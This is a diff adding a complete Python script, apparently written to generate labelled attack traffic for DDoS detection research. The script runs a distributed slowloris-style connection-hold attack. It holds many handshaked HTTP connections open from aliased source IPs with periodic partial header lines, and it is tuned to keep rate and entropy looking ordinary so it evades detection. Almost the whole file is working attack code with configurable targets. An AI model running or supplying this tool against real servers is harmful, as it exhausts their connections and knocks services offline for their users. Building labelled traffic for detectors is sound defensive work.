@@ -1,0 +1,69 @@
+#!/usr/bin/env python3
+"""
+DDoS label. Distributed connection hold: many real, fully handshaked TCP
+connections from many real source addresses, each held open for the whole
+session by one small header line every 10 to 15 seconds. The aggregate rate
+stays low and the sources are spread, so rate and entropy read as ordinary.
+The signal is in flow state: long lived flows, a high share of returning
+flows and few new connections per window.
+
+Each connection binds to the next address in the source file, so the host
+needs those addresses configured as aliases (the campaign setup does this).
+
+Usage: python3 ./flow_hold [targets_file] [source_ips_file] [duration_s] [num_connections]
+"""
+import random
+import socket
+import sys
+import time
+
+TARGETS_FILE = sys.argv[1] if len(sys.argv) > 1 else "/tmp/targets.txt"
+SOURCES_FILE = sys.argv[2] if len(sys.argv) > 2 else "/tmp/fc_source_ips.txt"
+DURATION = float(sys.argv[3]) if len(sys.argv) > 3 else 300.0
+NUM_CONNECTIONS = int(sys.argv[4]) if len(sys.argv) > 4 else 200
+
+with open(TARGETS_FILE) as f:
+    TARGETS = [line.strip() for line in f if line.strip()]
+with open(SOURCES_FILE) as f:
+    SOURCES = [line.strip() for line in f if line.strip()]
+
+
+def open_connection(n):
+    ip, port = random.choice(TARGETS).rsplit(":", 1)
+    try:
+        s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        s.settimeout(5)
+        s.bind((SOURCES[n % len(SOURCES)], 0))
+        s.connect((ip, int(port)))
+        s.send(f"GET /?{random.randint(0, 1_000_000)} HTTP/1.1\r\nHost: {ip}\r\n".encode())
+        return s
+    except OSError:
+        return None
+
+
+end = time.time() + DURATION
+conns = []
+for n in range(NUM_CONNECTIONS):
+    s = open_connection(n)
+    if s:
+        conns.append([s, time.time() + random.uniform(10, 15)])
+    time.sleep(random.uniform(0.02, 0.2))
+print(f"Holding {len(conns)} connections from {len(SOURCES)} sources for {DURATION:.0f}s.")
+
+while time.time() < end:
+    now = time.time()
+    for c in conns:
+        if now >= c[1]:
+            try:
+                c[0].send(f"X-a: {random.randint(0, 9999)}\r\n".encode())
+            except OSError:
+                c[0].close()
+                c[0] = open_connection(random.randrange(len(SOURCES))) or c[0]
+            c[1] = now + random.uniform(10, 15)
+    time.sleep(0.5)
+for c in conns:
+    try:
+        c[0].close()
+    except OSError:
+        pass
+print("Done.")
